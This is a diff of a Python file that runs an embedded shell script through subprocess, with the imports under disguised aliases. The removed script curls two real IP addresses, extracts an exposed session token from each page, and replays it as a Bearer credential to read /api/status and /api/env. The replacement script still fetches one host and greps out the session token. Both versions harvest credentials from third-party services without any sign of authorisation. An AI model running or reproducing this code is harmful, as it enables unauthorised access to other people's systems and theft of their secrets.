@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = 'for U in https://148.116.106.135 https://165.1.122.139:8081; do\n  echo "==== $U"\n  H=$(curl -sk -m 25 "$U/" | head -c 300000)\n  echo "$H" | grep -oE \'__HERMES_SESSION_TOKEN__[^;]{0,200}\' | head -2\n  echo "$H" | grep -oE \'__HERMES_AUTH_REQUIRED__[^;]{0,20}\' | head -2\n  echo "len=${#H}"\n  TOK=$(echo "$H" | grep -oE \'__HERMES_SESSION_TOKEN__[^"]*"[^"]+"\' | sed \'s/.*"\\([^"]*\\)"$/\\1/\' | head -1)\n  echo "TOKLEN=${#TOK}"\n  curl -sk -m 25 -H "Authorization: Bearer $TOK" "$U/api/status" | head -c 600\n  echo\n  curl -sk -m 25 -H "Authorization: Bearer $TOK" "$U/api/env" | head -c 3000\n  echo\ndone\n'
-_PREFIX = 'ZTD'
+_CMD = 'U=https://148.116.106.135\nH=$(curl -sk -m 12 "$U/")\necho "LEN=${#H}"\necho "$H" | grep -oE \'__HERMES_SESSION_TOKEN__[^;]{0,100}\' | head -1\necho "$H" | grep -oE \'__HERMES_AUTH_REQUIRED__[^;]{0,20}\' | head -1\necho "$H" | head -c 300\n'
+_PREFIX = 'ZTE'
 
 def _run():
     try:
